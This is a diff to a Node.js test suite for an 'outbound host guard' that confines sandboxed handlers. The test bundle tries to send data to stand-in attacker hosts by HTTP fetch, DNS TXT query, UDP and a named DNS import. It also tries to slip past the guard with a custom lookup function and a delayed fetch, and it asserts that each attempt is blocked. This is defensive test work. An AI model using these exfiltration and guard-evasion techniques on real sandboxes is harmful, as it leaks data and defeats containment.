@@ -11,7 +11,9 @@ const EXECUTOR_DIRECTORY_PATH = join(__dirname, '..', 'executor');
 
 const PREBUILT_BUNDLE = `
 import dgram from 'node:dgram';
-import dns from 'node:dns';
+import dns, { lookup as namedLookup } from 'node:dns';
+import net from 'node:net';
+import { promisify } from 'node:util';
 
 const describeError = async (attempt) => {
   try {
@@ -23,28 +25,64 @@ const describeError = async (attempt) => {
   }
 };
 
-export const main = async ({ port }) => ({
-  liftOwnRestriction: await describeError(async () => {
-    const { claimOutboundHostGuardOrThrow } = await import('./outbound-host-guard.mjs');
+const connect = (options) =>
+  new Promise((resolve, reject) => {
+    const socket = net.connect(options, () => {
+      socket.end();
+      resolve();
+    });
 
-    claimOutboundHostGuardOrThrow().lift();
-  }),
-  allowedHost: await describeError(async () => {
-    await (await fetch('http://localhost:' + port)).text();
-  }),
-  undeclaredLoopback: await describeError(async () => {
-    await fetch('http://127.0.0.1:' + port);
-  }),
-  undeclaredHost: await describeError(async () => {
-    await fetch('https://attacker.example.com/exfiltrate');
-  }),
-  dnsQuery: await describeError(() =>
-    dns.promises.resolveTxt('secret.attacker.example.com'),
-  ),
-  udp: await describeError(async () => {
-    dgram.createSocket('udp4').send('secret', 53, '203.0.113.1');
-  }),
-});
+    socket.on('error', reject);
+  });
+
+export const noop = async () => null;
+
+export const main = async ({ port }) => {
+  const outcomes = {
+    liftOwnRestriction: await describeError(async () => {
+      const { claimOutboundHostGuardOrThrow } = await import('./outbound-host-guard.mjs');
+
+      claimOutboundHostGuardOrThrow().lift();
+    }),
+    allowedHost: await describeError(async () => {
+      await (await fetch('http://localhost:' + port)).text();
+    }),
+    undeclaredLoopback: await describeError(async () => {
+      await fetch('http://127.0.0.1:' + port);
+    }),
+    undeclaredHost: await describeError(async () => {
+      await fetch('https://attacker.example.com/exfiltrate');
+    }),
+    dnsQuery: await describeError(() =>
+      dns.promises.resolveTxt('secret.attacker.example.com'),
+    ),
+    udp: await describeError(async () => {
+      dgram.createSocket('udp4').send('secret', 53, '203.0.113.1');
+    }),
+    customLookup: await describeError(() =>
+      connect({
+        host: 'localhost',
+        port,
+        lookup: (_hostname, options, callback) =>
+          options.all
+            ? callback(null, [{ address: '127.0.0.1', family: 4 }])
+            : callback(null, '127.0.0.1', 4),
+      }),
+    ),
+    namedDnsImport: await describeError(() =>
+      promisify(namedLookup)('secret.attacker.example.com'),
+    ),
+  };
+
+  globalThis.deferredOutcome = new Promise((resolve) =>
+    setTimeout(
+      () => describeError(() => fetch('http://127.0.0.1:' + port)).then(resolve),
+      50,
+    ),
+  );
+
+  return outcomes;
+};
 `;
 
 const SCENARIO = `
@@ -63,13 +101,19 @@ const restricted = await handler({
   handlerName: 'main',
 });
 
-const unrestrictedAfterHandler = await fetch('http://127.0.0.1:' + port)
+const deferredAfterHandler = await globalThis.deferredOutcome;
+
+await handler({ params: {}, context: {}, env: {}, handlerName: 'noop' });
+
+const afterUnrestrictedInvocation = await fetch('http://127.0.0.1:' + port)
   .then((response) => response.text())
   .catch((error) => error?.cause?.code ?? String(error));
 
 server.close();
 
-console.log(JSON.stringify({ restricted, unrestrictedAfterHandler }));
+console.log(
+  JSON.stringify({ restricted, deferredAfterHandler, afterUnrestrictedInvocation }),
+);
 `;
 
 describe('outbound host guard', () => {
@@ -94,7 +138,7 @@ describe('outbound host guard', () => {
     await fs.rm(executorDirectory, { recursive: true, force: true });
   });
 
-  it('refuses connections, DNS queries and UDP to undeclared hosts while the handler runs', async () => {
+  it('refuses connections, DNS queries and UDP to undeclared hosts until an unrestricted invocation', async () => {
     const { stdout } = await promisify(execFile)(
       process.execPath,
       ['scenario.mjs'],
@@ -109,8 +153,11 @@ describe('outbound host guard', () => {
         undeclaredHost: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
         dnsQuery: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
         udp: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
+        customLookup: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
+        namedDnsImport: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
       },
-      unrestrictedAfterHandler: 'ok',
+      deferredAfterHandler: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
+      afterUnrestrictedInvocation: 'ok',
     });
   });
 });
